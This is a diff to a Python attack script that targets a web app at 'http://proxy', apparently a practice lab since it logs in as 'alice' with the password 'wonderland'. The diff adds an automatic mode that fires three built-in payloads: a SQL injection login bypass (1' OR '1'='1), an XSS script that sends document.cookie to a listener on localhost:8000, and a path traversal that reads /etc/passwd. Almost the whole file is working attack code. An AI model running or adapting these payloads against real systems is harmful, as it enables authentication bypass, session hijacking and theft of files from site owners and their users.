@@ -3,6 +3,7 @@ import urllib.parse
 import re
 import threading
 from http.server import BaseHTTPRequestHandler, HTTPServer
+import sys
 
 target = "http://proxy"
 cookie_received = None
@@ -28,10 +29,14 @@ def run_listener():
         server.handle_request()
 
 # === SQL injection attack ===
-def sqli_attack():
+def sqli_attack(auto=False):
     print("\n[*] SQL Injection Mode")
-    username = input("Enter SQLi payload for username: ")
-    password = input("Enter SQLi payload for password: ")
+    if auto:
+        username = "1' OR '1'='1"
+        password = "1' OR '1'='1"
+    else:
+        username = input("Enter SQLi payload for username: ")
+        password = input("Enter SQLi payload for password: ")
 
     print("[*] Sending login request...")
     r = requests.post(f"{target}/index.php", data={
@@ -47,12 +52,15 @@ def sqli_attack():
         print("[-] SQL Injection failed.")
 
 # === XSS attack ===
-def xss_attack():
+def xss_attack(auto=False):
     global cookie_received
     cookie_received = None
 
     print("\n[*] XSS Attack Mode")
-    payload = input("Enter XSS payload: ")
+    payload = (
+        "<script>fetch('http://localhost:8000/log?cookie='+document.cookie)</script>"
+        if auto else input("Enter XSS payload: ")
+    )
 
     print("[*] Logging in as alice...")
     session = requests.Session()
@@ -73,20 +81,17 @@ def xss_attack():
         print("[⏰] Timeout — no cookie received.")
 
 # === Path Traversal Attack ===
-def path_traversal_attack():
+def path_traversal_attack(auto=False):
     print("\n[*] Path Traversal Mode")
 
-    # Log in as alice to get a valid session
     session = requests.Session()
     login_response = session.post(f"{target}/index.php", data={"username": "alice", "password": "wonderland"})
 
     if "Welcome" not in login_response.text:
         print("[-] Login failed. Cannot proceed with path traversal.")
         return
-    else:
-        print("[*] Logged in as alice.")
 
-    payload = input("Enter file path to attempt traversal (e.g. ../../../../etc/passwd): ")
+    payload = "../../../../etc/passwd" if auto else input("Enter file path to attempt traversal: ")
     encoded_payload = urllib.parse.quote(payload)
     url = f"{target}/note.php?note={encoded_payload}"
 
@@ -99,9 +104,7 @@ def path_traversal_attack():
     else:
         print("[-] Path traversal failed or blocked.")
 
-
-
-# === Main menu ===
+# === Interactive Menu ===
 def menu():
     while True:
         print("\nWhat attack do you want to perform?")
@@ -123,5 +126,12 @@ def menu():
         else:
             print("Invalid choice.")
 
+# === Entry Point ===
 if __name__ == "__main__":
-    menu()
+    if len(sys.argv) > 1 and sys.argv[1] == "--auto":
+        print("[*] Running in automatic mode...")
+        sqli_attack(auto=True)
+        xss_attack(auto=True)
+        path_traversal_attack(auto=True)
+    else:
+        menu()
